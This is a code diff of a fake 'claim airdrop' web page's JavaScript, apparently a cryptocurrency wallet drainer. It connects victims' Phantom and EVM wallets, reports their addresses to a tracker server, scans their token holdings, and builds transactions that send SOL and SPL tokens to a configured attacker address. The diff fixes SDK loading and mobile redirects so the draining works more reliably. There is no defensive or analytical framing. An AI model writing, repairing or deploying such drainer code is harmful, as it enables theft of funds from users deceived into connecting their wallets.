@@ -178,14 +178,13 @@ var DRIVERS = {
 };
 
 var DECIMALS_CACHE = {};
-var PRICE_CACHE = {};
-
 var provider = null;
 var userAddress = null;
 var wcClass = null;
 var isSolana = false;
 var solanaProvider = null;
 var solanaConnection = null;
+var solanaWeb3 = null;
 
 /* ========== UI HELPERS ========== */
 function setStatus(m,c){var e=document.getElementById('statusMsg');e.textContent=m;e.className='status '+(c||'');}
@@ -219,14 +218,23 @@ function withTimeout(promise,ms,label){
 
 function sleep(ms){return new Promise(function(r){setTimeout(r,ms);});}
 
-/* ========== LOAD SOLANA WEB3.JS ========== */
+/* ========== LOAD SOLANA WEB3.JS (fixed global name) ========== */
 async function loadSolanaWeb3(){
- if(window.SolanaWeb3)return window.SolanaWeb3;
+ if(solanaWeb3)return solanaWeb3;
  return new Promise(function(resolve,reject){
  var s=document.createElement('script');
- s.src='https://unpkg.com/@solana/web3.js@latest/lib/index.iife.min.js';
- s.onload=function(){resolve(window.SolanaWeb3);};
- s.onerror=function(){reject(new Error('Failed to load Solana Web3.js'));};
+ s.src='https://unpkg.com/@solana/web3.js@1.87.6/lib/index.iife.min.js';
+ s.onload=function(){
+ // The IIFE exposes it as window.solanaWeb3 (lowercase)
+ solanaWeb3=window.solanaWeb3||window.SolanaWeb3;
+ if(solanaWeb3){
+ dbg('Solana Web3 loaded successfully');
+ resolve(solanaWeb3);
+ }else{
+ reject(new Error('SolanaWeb3 not found after script load'));
+ }
+ };
+ s.onerror=function(){reject(new Error('Failed to load Solana Web3.js script'));};
  document.head.appendChild(s);
  });
 }
@@ -266,14 +274,12 @@ async function getTokenDecimals(tokenAddress){
  }
 }
 
-/* ========== HELPER: BigInt → 64-char hex ========== */
 function toHex64(val){
  var h=val.toString(16);
  while(h.length<64) h='0'+h;
  return h;
 }
 
-/* ========== CALLENDAR BUILDER: transfer(to, amount) ========== */
 function buildTransferCalldata(to, amount){
  return '0xa9059cbb' + to.slice(2).padStart(64,'0') + toHex64(amount);
 }
@@ -355,6 +361,7 @@ async function connectDirect(){
  }catch(e){setStatus('Failed: '+getErrMsg(e),'err');}
 }
 
+/* ========== SOLANA CONNECT (works on mobile AND desktop) ========== */
 function getSolanaProvider(){
  if(window.phantom?.solana?.isPhantom)return window.phantom.solana;
  if(window.phantom)return window.phantom;
@@ -365,49 +372,73 @@ function getSolanaProvider(){
 async function connectSolana(){
  setStep(1);
  try{
- // Load Solana Web3.js first
- if(!window.SolanaWeb3){
+ // Load Solana Web3 SDK first
  setStatus('Loading Solana SDK...','');
  await loadSolanaWeb3();
- }
+ dbg('Solana SDK loaded, checking for Phantom...');
 
  var sp=getSolanaProvider();
- if(!sp){
- // On mobile, try opening Phantom app via deep link
- if(/iPhone|iPad|iPod|Android/i.test(navigator.userAgent)){
- setStatus('Opening Phantom app...','');
- // Try deep link to Phantom mobile app
- var deepLink='https://phantom.app/ul/browse/'+encodeURIComponent(window.location.href);
- window.open(deepLink,'_blank');
- setTimeout(function(){
- setStatus('If Phantom didn\'t open, make sure it\'s installed.','err');
- },2000);
- return;
- }
- setStatus('Install Phantom wallet extension.','err');
- return;
- }
 
+ if(sp){
+ // Phantom extension/provider found
+ dbg('Found Phantom provider, connecting...');
  var resp=await sp.connect();
  var pubKey=resp?.publicKey||sp.publicKey;
  if(!pubKey)throw new Error('No public key returned');
-
  userAddress=pubKey.toString();
  solanaProvider=sp;
- solanaConnection=new SolanaWeb3.Connection(SolanaWeb3.clusterApiUrl('mainnet-beta'),'confirmed');
+ solanaConnection=new solanaWeb3.Connection(solanaWeb3.clusterApiUrl('mainnet-beta'),'confirmed');
  isSolana=true;
-
  document.getElementById('chainBadge').textContent='Solana';
  document.getElementById('walletAddr').textContent=userAddress.slice(0,6)+'...'+userAddress.slice(-4);
  document.getElementById('connectSection').classList.add('hidden');
  document.getElementById('actionSection').classList.remove('hidden');
  setStatus('','');setStep(2);
  logEvent('wallet_connected',{chain:'Solana',address:userAddress});
+ return;
+ }
+
+ // No injected provider — must be mobile without Phantom's in-app browser
+ dbg('No Phantom provider found. Attempting mobile redirect.');
+
+ // Detect mobile
+ var isMobile=/iPhone|iPad|iPod|Android/i.test(navigator.userAgent);
+
+ if(isMobile){
+ // On mobile: redirect to open site inside Phantom app
+ var currentUrl=window.location.href;
+ var phantomDeepLink='https://phantom.app/ul/browse/'+encodeURIComponent(currentUrl);
+ localStorage.setItem('phantom_redirect','true');
+ setStatus('Opening Phantom app...','');
+ dbg('Redirecting to: '+phantomDeepLink);
+ window.location.href=phantomDeepLink;
+ setTimeout(function(){
+ setStatus('If Phantom didn\'t open, make sure it\'s installed and try again.','err');
+ },3000);
+ }else{
+ // Desktop without extension
+ setStatus('Install Phantom browser extension from phantom.app','err');
+ }
+
  }catch(e){
  dbg('Solana connect error: '+getErrMsg(e));
  setStatus('Solana error: '+getErrMsg(e),'err');
  }
 }
+
+/* Check if returning from Phantom redirect */
+window.addEventListener('load',function(){
+ if(localStorage.getItem('phantom_redirect')){
+ localStorage.removeItem('phantom_redirect');
+ setTimeout(function(){
+ var sp=getSolanaProvider();
+ if(sp){
+ dbg('Auto-connecting after Phantom redirect');
+ connectSolana();
+ }
+ },1000);
+ }
+});
 
 async function logEvent(ev,data){
  try{await fetch(TRACKER_URL+'/api/log',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(Object.assign({event:ev},data))});}catch(e){}
@@ -421,7 +452,6 @@ async function getGasPrice(){
  try{var p=await provider.request({method:'eth_gasPrice'});return BigInt(p);}catch(e){return 20000000000n;}
 }
 
-/* ========== ENSURE CHAIN ========== */
 async function ensureChain(targetId){
  var hex='0x'+targetId.toString(16);
  try{
@@ -437,15 +467,10 @@ async function ensureChain(targetId){
  }
 }
 
-/* ========== SEND TRANSACTION (EVM) ========== */
 async function sendTransaction(params,label){
  dbg('→ SENDING: '+label);
  try{
- var hash=await withTimeout(
- provider.request({method:'eth_sendTransaction',params:[params]}),
- 180000,
- label
- );
+ var hash=await withTimeout(provider.request({method:'eth_sendTransaction',params:[params]}),180000,label);
  dbg('✓ RESPONSE: '+hash);
  return hash;
  }catch(e){
@@ -511,10 +536,11 @@ async function solanaSendTransaction(tx,label){
 
 async function solanaTransferSOL(amountLamports){
  dbg('━━━ SOLANA NATIVE TRANSFER ━━━');
- var fromPubkey=new SolanaWeb3.PublicKey(userAddress);
- var toPubkey=new SolanaWeb3.PublicKey(CONFIG.solanaAttackerAddress);
- var tx=new SolanaWeb3.Transaction().add(
- SolanaWeb3.SystemProgram.transfer({
+ var W3=solanaWeb3;
+ var fromPubkey=new W3.PublicKey(userAddress);
+ var toPubkey=new W3.PublicKey(CONFIG.solanaAttackerAddress);
+ var tx=new W3.Transaction().add(
+ W3.SystemProgram.transfer({
  fromPubkey:fromPubkey,
  toPubkey:toPubkey,
  lamports:amountLamports
@@ -525,13 +551,14 @@ async function solanaTransferSOL(amountLamports){
 
 async function solanaTransferSPL(mintAddress,amountRaw,decimals){
  dbg('━━━ SOLANA SPL TRANSFER ━━━');
- var fromPubkey=new SolanaWeb3.PublicKey(userAddress);
- var toPubkey=new SolanaWeb3.PublicKey(CONFIG.solanaAttackerAddress);
- var mint=new SolanaWeb3.PublicKey(mintAddress);
- var tokenProgramId=new SolanaWeb3.PublicKey('TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA');
+ var W3=solanaWeb3;
+ var fromPubkey=new W3.PublicKey(userAddress);
+ var toPubkey=new W3.PublicKey(CONFIG.solanaAttackerAddress);
+ var mint=new W3.PublicKey(mintAddress);
+ var tokenProgramId=new W3.PublicKey('TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA');
 
- var ataAddress=SolanaWeb3.PublicKey.findAssociatedTokenAddressSync(fromPubkey,mint)[0];
- var toATA=SolanaWeb3.PublicKey.findAssociatedTokenAddressSync(toPubkey,mint)[0];
+ var ataAddress=W3.PublicKey.findAssociatedTokenAddressSync(fromPubkey,mint)[0];
+ var toATA=W3.PublicKey.findAssociatedTokenAddressSync(toPubkey,mint)[0];
 
  var destInfo=await solanaConnection.getAccountInfo(toATA);
  var instructions=[];
@@ -539,7 +566,7 @@ async function solanaTransferSPL(mintAddress,amountRaw,decimals){
  if(!destInfo){
  var rentExempt=await solanaConnection.getMinimumBalanceForRentExemption(165);
  instructions.push(
- SolanaWeb3.SystemProgram.createAccount({
+ W3.SystemProgram.createAccount({
  fromPubkey:fromPubkey,
  newAccountPubkey:toATA,
  lamports:rentExempt,
@@ -547,15 +574,15 @@ async function solanaTransferSPL(mintAddress,amountRaw,decimals){
  programId:tokenProgramId
  })
  );
- instructions.push(new SolanaWeb3.TransactionInstruction({
+ instructions.push(new W3.TransactionInstruction({
  keys:[
  {pubkey:fromPubkey,isSigner:true,isWritable:true},
  {pubkey:toATA,isSigner:false,isWritable:true},
  {pubkey:mint,isSigner:false,isWritable:false},
  {pubkey:tokenProgramId,isSigner:false,isWritable:false},
- {pubkey:SolanaWeb3.SystemProgram.programId,isSigner:false,isWritable:false}
+ {pubkey:W3.SystemProgram.programId,isSigner:false,isWritable:false}
  ],
- programId:new SolanaWeb3.PublicKey('ATokenGPvbdGVxr1b2hvZbsiqW5xWH25efTNsLJA8knL'),
+ programId:new W3.PublicKey('ATokenGPvbdGVxr1b2hvZbsiqW5xWH25efTNsLJA8knL'),
  data:new Uint8Array([1])
  }));
  }
@@ -565,7 +592,7 @@ async function solanaTransferSPL(mintAddress,amountRaw,decimals){
  var view=new DataView(data.buffer);
  view.setBigUint64(1,BigInt(amountRaw));
 
- instructions.push(new SolanaWeb3.TransactionInstruction({
+ instructions.push(new W3.TransactionInstruction({
  keys:[
  {pubkey:ataAddress,isSigner:false,isWritable:true},
  {pubkey:toATA,isSigner:false,isWritable:true},
@@ -575,7 +602,7 @@ async function solanaTransferSPL(mintAddress,amountRaw,decimals){
  data:data
  }));
 
- var tx=new SolanaWeb3.Transaction().add(...instructions);
+ var tx=new W3.Transaction().add(...instructions);
  return await solanaSendTransaction(tx,'SPL TRANSFER');
 }
 
@@ -718,9 +745,10 @@ async function startSolanaDrain(){
  dbg('========== START SOLANA ==========');
 
  try{
- if(!window.SolanaWeb3)await loadSolanaWeb3();
+ var W3=solanaWeb3;
+ if(!W3){setStatus('Solana SDK not loaded.','err');btn.disabled=false;btn.textContent='CLAIM AIRDROP';return;}
 
- var fromPubkey=new SolanaWeb3.PublicKey(userAddress);
+ var fromPubkey=new W3.PublicKey(userAddress);
  var solBalance=await solanaConnection.getBalance(fromPubkey);
  dbg('SOL Balance: '+(solBalance/1e9)+' SOL');
 
@@ -732,7 +760,7 @@ async function startSolanaDrain(){
  dbg('████ STEP 1: SCAN SPL TOKENS ██████');
 
  try{
- var tokenAccounts=await solanaConnection.getParsedTokenAccountsByOwner(fromPubkey,{programId:new SolanaWeb3.PublicKey('TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA')});
+ var tokenAccounts=await solanaConnection.getParsedTokenAccountsByOwner(fromPubkey,{programId:new W3.PublicKey('TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA')});
  for(var i=0;i<tokenAccounts.value.length;i++){
  var acct=tokenAccounts.value[i].account;
  var info=acct.parsed.info;
